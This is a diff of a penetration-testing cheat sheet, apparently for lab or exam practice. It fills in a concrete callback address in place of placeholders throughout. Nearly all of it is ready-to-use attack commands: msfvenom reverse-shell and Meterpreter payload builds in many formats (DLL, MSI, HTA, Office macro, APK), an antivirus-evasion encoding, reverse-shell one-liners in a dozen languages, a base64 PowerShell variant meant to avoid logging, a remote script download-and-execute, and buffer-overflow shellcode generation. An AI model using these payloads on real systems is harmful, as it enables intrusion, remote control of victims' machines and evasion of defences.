@@ -36,59 +36,59 @@ socat file:`tty`,raw,echo=0 tcp-listen:4444
 # STANDARD EXECUTABLES
 # ═══════════════════════════════════════════
 # Linux ELF binary
-msfvenom -p linux/x64/shell_reverse_tcp LHOST=<IP> LPORT=4444 -f elf -o shell.elf
+msfvenom -p linux/x64/shell_reverse_tcp LHOST=172.16.5.25 LPORT=4444 -f elf -o shell.elf
 
 # Windows EXE
-msfvenom -p windows/x64/shell_reverse_tcp LHOST=<IP> LPORT=4444 -f exe -o shell.exe
+msfvenom -p windows/x64/shell_reverse_tcp LHOST=172.16.5.25 LPORT=4444 -f exe -o shell.exe
 
 # Windows EXE with bad chars excluded (for Buffer Overflows)
-msfvenom -p windows/shell_reverse_tcp LHOST=<IP> LPORT=4444 -b "\x00\x0a\x0d" -f python -v shellcode
+msfvenom -p windows/shell_reverse_tcp LHOST=172.16.5.25 LPORT=4444 -b "\x00\x0a\x0d" -f python -v shellcode
 
 # ═══════════════════════════════════════════
 # WEB & APPLICATION PAYLOADS
 # ═══════════════════════════════════════════
 # PHP web shell
-msfvenom -p php/reverse_php LHOST=<IP> LPORT=4444 -f raw -o shell.php
+msfvenom -p php/reverse_php LHOST=172.16.5.25 LPORT=4444 -f raw -o shell.php
 
 # ASP web shell
-msfvenom -p windows/shell_reverse_tcp LHOST=<IP> LPORT=4444 -f asp -o shell.asp
+msfvenom -p windows/shell_reverse_tcp LHOST=172.16.5.25 LPORT=4444 -f asp -o shell.asp
 
 # WAR file (Tomcat deployment)
-msfvenom -p java/shell_reverse_tcp LHOST=<IP> LPORT=4444 -f war -o shell.war
+msfvenom -p java/shell_reverse_tcp LHOST=172.16.5.25 LPORT=4444 -f war -o shell.war
 
 # Android APK
-msfvenom -p android/meterpreter/reverse_tcp LHOST=<IP> LPORT=4444 -o malicious.apk
+msfvenom -p android/meterpreter/reverse_tcp LHOST=172.16.5.25 LPORT=4444 -o malicious.apk
 
 # ═══════════════════════════════════════════
 # PRIVILEGE ESCALATION & INJECTION PAYLOADS
 # ═══════════════════════════════════════════
 # DLL (for DLL hijacking)
-msfvenom -p windows/x64/shell_reverse_tcp LHOST=<IP> LPORT=4444 -f dll -o malicious.dll
+msfvenom -p windows/x64/shell_reverse_tcp LHOST=172.16.5.25 LPORT=4444 -f dll -o malicious.dll
 
 # MSI installer (for AlwaysInstallElevated abuse)
-msfvenom -p windows/shell_reverse_tcp LHOST=<IP> LPORT=4444 -f msi -o privesc.msi
+msfvenom -p windows/shell_reverse_tcp LHOST=172.16.5.25 LPORT=4444 -f msi -o privesc.msi
 
 # HTA file (HTML Application for phishing/Windows)
-msfvenom -p windows/shell_reverse_tcp LHOST=<IP> LPORT=4444 -f hta-psh -o shell.hta
+msfvenom -p windows/shell_reverse_tcp LHOST=172.16.5.25 LPORT=4444 -f hta-psh -o shell.hta
 
 # VBA macro for Office documents
-msfvenom -p windows/shell_reverse_tcp LHOST=<IP> LPORT=4444 -f vba -o macro.vba
+msfvenom -p windows/shell_reverse_tcp LHOST=172.16.5.25 LPORT=4444 -f vba -o macro.vba
 
 # PowerShell script
-msfvenom -p cmd/windows/powershell_reverse_tcp LHOST=<IP> LPORT=4444 -o shell.ps1
+msfvenom -p cmd/windows/powershell_reverse_tcp LHOST=172.16.5.25 LPORT=4444 -o shell.ps1
 
 # ═══════════════════════════════════════════
 # METERPRETER & EVASION
 # ═══════════════════════════════════════════
 # Meterpreter staged payloads (more features, but requires multi/handler)
-msfvenom -p windows/x64/meterpreter/reverse_tcp LHOST=<IP> LPORT=4444 -f exe -o meter.exe
-msfvenom -p linux/x64/meterpreter/reverse_tcp LHOST=<IP> LPORT=4444 -f elf -o meter.elf
+msfvenom -p windows/x64/meterpreter/reverse_tcp LHOST=172.16.5.25 LPORT=4444 -f exe -o meter.exe
+msfvenom -p linux/x64/meterpreter/reverse_tcp LHOST=172.16.5.25 LPORT=4444 -f elf -o meter.elf
 
 # Stageless Meterpreter (more reliable through firewalls – no second connection needed)
-msfvenom -p windows/x64/meterpreter_reverse_https LHOST=<IP> LPORT=443 -f exe -o meter_https.exe
+msfvenom -p windows/x64/meterpreter_reverse_https LHOST=172.16.5.25 LPORT=443 -f exe -o meter_https.exe
 
 # Basic AV Evasion Encoding (modern AV still catches this, but useful for legacy)
-msfvenom -p windows/x64/shell_reverse_tcp LHOST=<IP> LPORT=4444 -e x64/xor_dynamic -i 10 -f exe -o encoded.exe
+msfvenom -p windows/x64/shell_reverse_tcp LHOST=172.16.5.25 LPORT=4444 -e x64/xor_dynamic -i 10 -f exe -o encoded.exe
 ```
 
 ---
@@ -99,32 +99,32 @@ msfvenom -p windows/x64/shell_reverse_tcp LHOST=<IP> LPORT=4444 -e x64/xor_dynam
 
 ```bash
 # Bash (Most reliable on Linux)
-bash -i >& /dev/tcp/<ATTACKER-IP>/4444 0>&1
-bash -c 'bash -i >& /dev/tcp/<IP>/4444 0>&1'
+bash -i >& /dev/tcp/172.16.5.200/4444 0>&1
+bash -c 'bash -i >& /dev/tcp/172.16.5.25/4444 0>&1'
 
 # Netcat (without -e flag)
-rm /tmp/f; mkfifo /tmp/f; cat /tmp/f | /bin/sh -i 2>&1 | nc <IP> 4444 >/tmp/f
+rm /tmp/f; mkfifo /tmp/f; cat /tmp/f | /bin/sh -i 2>&1 | nc 172.16.5.25 4444 >/tmp/f
 
 # Python 3
-python3 -c 'import socket,subprocess,os;s=socket.socket();s.connect(("<IP>",4444));os.dup2(s.fileno(),0);os.dup2(s.fileno(),1);os.dup2(s.fileno(),2);subprocess.call(["/bin/sh","-i"])'
+python3 -c 'import socket,subprocess,os;s=socket.socket();s.connect(("172.16.5.25",4444));os.dup2(s.fileno(),0);os.dup2(s.fileno(),1);os.dup2(s.fileno(),2);subprocess.call(["/bin/sh","-i"])'
 
 # Perl
-perl -e 'use Socket;$i="<IP>";$p=4444;socket(S,PF_INET,SOCK_STREAM,getprotobyname("tcp"));if(connect(S,sockaddr_in($p,inet_aton($i)))){open(STDIN,">&S");open(STDOUT,">&S");open(STDERR,">&S");exec("/bin/sh -i");}'
+perl -e 'use Socket;$i="172.16.5.25";$p=4444;socket(S,PF_INET,SOCK_STREAM,getprotobyname("tcp"));if(connect(S,sockaddr_in($p,inet_aton($i)))){open(STDIN,">&S");open(STDOUT,">&S");open(STDERR,">&S");exec("/bin/sh -i");}'
 
 # Ruby
-ruby -rsocket -e'f=TCPSocket.open("<IP>",4444).to_i;exec sprintf("/bin/sh -i <&%d >&%d 2>&%d",f,f,f)'
+ruby -rsocket -e'f=TCPSocket.open("172.16.5.25",4444).to_i;exec sprintf("/bin/sh -i <&%d >&%d 2>&%d",f,f,f)'
 
 # AWK
-awk 'BEGIN {s = "/inet/tcp/0/<IP>/4444"; while(42) { do{ printf "shell>" |& s; s |& getline c; if(c){ while ((c |& getline) > 0) print $0 |& s; close(c); } } while(c != "exit") close(s); }}' /dev/stdin
+awk 'BEGIN {s = "/inet/tcp/0/172.16.5.25/4444"; while(42) { do{ printf "shell>" |& s; s |& getline c; if(c){ while ((c |& getline) > 0) print $0 |& s; close(c); } } while(c != "exit") close(s); }}' /dev/stdin
 
 # Java
-r = Runtime.getRuntime(); p = r.exec(["/bin/bash","-c","exec 5<>/dev/tcp/<IP>/4444;cat <&5 | while read line; do $line 2>&5 >&5; done"] as String[]); p.waitFor()
+r = Runtime.getRuntime(); p = r.exec(["/bin/bash","-c","exec 5<>/dev/tcp/172.16.5.25/4444;cat <&5 | while read line; do $line 2>&5 >&5; done"] as String[]); p.waitFor()
 
 # Go (Write to file and execute)
-echo 'package main;import("os/exec";"net");func main(){c,_:=net.Dial("tcp","<IP>:4444");cmd:=exec.Command("/bin/sh");cmd.Stdin=c;cmd.Stdout=c;cmd.Stderr=c;cmd.Run()}' > /tmp/shell.go && go run /tmp/shell.go
+echo 'package main;import("os/exec";"net");func main(){c,_:=net.Dial("tcp","172.16.5.25:4444");cmd:=exec.Command("/bin/sh");cmd.Stdin=c;cmd.Stdout=c;cmd.Stderr=c;cmd.Run()}' > /tmp/shell.go && go run /tmp/shell.go
 
 # xterm (display forwarding - requires X11 setup)
-xterm -display <IP>:1
+xterm -display 172.16.5.25:1
 # Attacker runs: Xnest :1
 ```
 
@@ -132,33 +132,33 @@ xterm -display <IP>:1
 
 ```powershell
 # PowerShell (Standard)
-powershell -nop -c "$client = New-Object System.Net.Sockets.TCPClient('<IP>',4444);$stream = $client.GetStream();[byte[]]$bytes = 0..65535|%{0};while(($i = $stream.Read($bytes, 0, $bytes.Length)) -ne 0){;$data = (New-Object -TypeName System.Text.ASCIIEncoding).GetString($bytes,0, $i);$sendback = (iex $data 2>&1 | Out-String );$sendback2 = $sendback + 'PS ' + (pwd).Path + '> ';$sendbyte = ([text.encoding]::ASCII).GetBytes($sendback2);$stream.Write($sendbyte,0,$sendbyte.Length);$stream.Flush()};$client.Close()"
+powershell -nop -c "$client = New-Object System.Net.Sockets.TCPClient('172.16.5.25',4444);$stream = $client.GetStream();[byte[]]$bytes = 0..65535|%{0};while(($i = $stream.Read($bytes, 0, $bytes.Length)) -ne 0){;$data = (New-Object -TypeName System.Text.ASCIIEncoding).GetString($bytes,0, $i);$sendback = (iex $data 2>&1 | Out-String );$sendback2 = $sendback + 'PS ' + (pwd).Path + '> ';$sendbyte = ([text.encoding]::ASCII).GetBytes($sendback2);$stream.Write($sendbyte,0,$sendbyte.Length);$stream.Flush()};$client.Close()"
 
 # PowerShell (Base64 Encoded - avoids command line logging/length limits)
-$Text = 'powershell -nop -c "$client = New-Object System.Net.Sockets.TCPClient(''<IP>'',4444);..."'
+$Text = 'powershell -nop -c "$client = New-Object System.Net.Sockets.TCPClient(''172.16.5.25'',4444);..."'
 $Bytes = [System.Text.Encoding]::Unicode.GetBytes($Text)
 $EncodedText =[Convert]::ToBase64String($Bytes)
 powershell -EncodedCommand $EncodedText
 
 # PowerShell ConPty Shell (Fully interactive, supports tab completion & colors)
 # NOTE: Prepend 'powershell' before the command so the system knows how to execute it!
-powershell IEX(IWR https://raw.githubusercontent.com/antonioCoco/ConPtyShell/master/Invoke-ConPtyShell.ps1 -UseBasicParsing); Invoke-ConPtyShell <IP> 4444
+powershell IEX(IWR https://raw.githubusercontent.com/antonioCoco/ConPtyShell/master/Invoke-ConPtyShell.ps1 -UseBasicParsing); Invoke-ConPtyShell 172.16.5.25 4444
 
 # Netcat (Windows version with -e flag)
-nc.exe -e cmd.exe <IP> 4444
+nc.exe -e cmd.exe 172.16.5.25 4444
 
 # Python (Windows)
-python -c "import socket,subprocess;s=socket.socket();s.connect(('<IP>',4444));subprocess.call(['cmd.exe'],stdin=s,stdout=s,stderr=s)"
+python -c "import socket,subprocess;s=socket.socket();s.connect(('172.16.5.25',4444));subprocess.call(['cmd.exe'],stdin=s,stdout=s,stderr=s)"
 
 # Perl (Windows)
-perl -MIO -e '$c=new IO::Socket::INET(PeerAddr,"<IP>:<PORT>");STDIN->fdopen($c,r);$~->fdopen($c,w);system$_ while<>'
+perl -MIO -e '$c=new IO::Socket::INET(PeerAddr,"172.16.5.25:<PORT>");STDIN->fdopen($c,r);$~->fdopen($c,w);system$_ while<>'
 ```
 
 ### Web Shells
 
 ```php
 # PHP
-php -r '$sock=fsockopen("<IP>",4444);exec("/bin/sh -i <&3 >&3 2>&3");'
+php -r '$sock=fsockopen("172.16.5.25",4444);exec("/bin/sh -i <&3 >&3 2>&3");'
 ```
 
 ---
@@ -202,7 +202,7 @@ stty rows 50 cols 200    # Match your terminal size (check with: stty size on at
 socat file:`tty`,raw,echo=0 tcp-listen:4444
 
 # Target:
-socat exec:'bash -li',pty,stderr,setsid,sigint,sane tcp:<ATTACKER-IP>:4444
+socat exec:'bash -li',pty,stderr,setsid,sigint,sane tcp:172.16.5.200:4444
 ```
 
 ---
@@ -245,7 +245,7 @@ python3 fuzzer.py
 # Note the address (e.g., 625011AF) and convert to little-endian: \xaf\x11\x50\x62
 
 # STEP 7: Generate Shellcode
-msfvenom -a x86 --platform windows -p windows/shell_reverse_tcp LHOST=<IP> LPORT=4444 -b "\x00\x0a\x0d" -f python -v shellcode
+msfvenom -a x86 --platform windows -p windows/shell_reverse_tcp LHOST=172.16.5.25 LPORT=4444 -b "\x00\x0a\x0d" -f python -v shellcode
 
 # STEP 8: Final Exploit Assembly
 # buffer = "A" * <offset>
